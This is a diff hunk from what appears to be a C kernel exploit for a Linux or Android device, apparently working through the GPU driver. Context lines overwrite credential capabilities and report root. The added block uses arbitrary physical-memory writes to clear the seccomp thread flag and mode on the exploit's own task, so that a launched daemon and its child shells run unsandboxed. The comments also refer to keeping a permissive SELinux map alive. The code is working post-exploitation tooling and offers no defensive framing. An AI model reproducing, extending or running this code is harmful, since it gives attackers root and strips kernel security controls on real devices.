@@ -2422,6 +2422,27 @@ int main(int argc, char **argv)
                 map_write(cp2 + 0x48ull, ones, 8); /* cap_ambient */
                 printf("[+] a%d: ROOT uid=%d gid=%d\n", a, getuid(), getgid());
 
+                /* Disable seccomp on our own task BEFORE launching ionx-core so
+                 * the daemon and all its child shells run with Seccomp: 0.
+                 * Mandatory order: clear TIF_SECCOMP (thread flags bit 11) FIRST,
+                 * then seccomp.mode=0 (otherwise __secure_computing hits BUG()).
+                 * task+0 = thread_info.flags, task+0x890 = seccomp.mode (verified
+                 * via __secure_computing.cfi disassembly). */
+                {
+                    uint64_t tf = 0;
+                    uint32_t sm = 0;
+                    map_read(task_phys + 0x0ull, &tf, 8);
+                    map_read(task_phys + 0x890ull, &sm, 4);
+                    uint64_t ntf = tf & ~(1ULL << 11);
+                    int w1 = map_write(task_phys + 0x0ull, &ntf, 8);
+                    uint32_t z = 0;
+                    int w2 = map_write(task_phys + 0x890ull, &z, 4);
+                    long pr = prctl(PR_GET_SECCOMP, 0, 0, 0, 0);
+                    printf("[*] seccomp clear: flags=%llx mode_before=%u w1=%d w2=%d PR_GET_SECCOMP=%ld\n",
+                           (unsigned long long)tf, sm, w1, w2, pr);
+                    log_sync();
+                }
+
                 /* Keep the GPU kctx (and thus the drain region's physical pages,
                  * including scratch_va that holds permissive_map's ebitmap) alive
                  * forever WITHOUT relying on /proc/self/pagemap or mlock+pagemap.
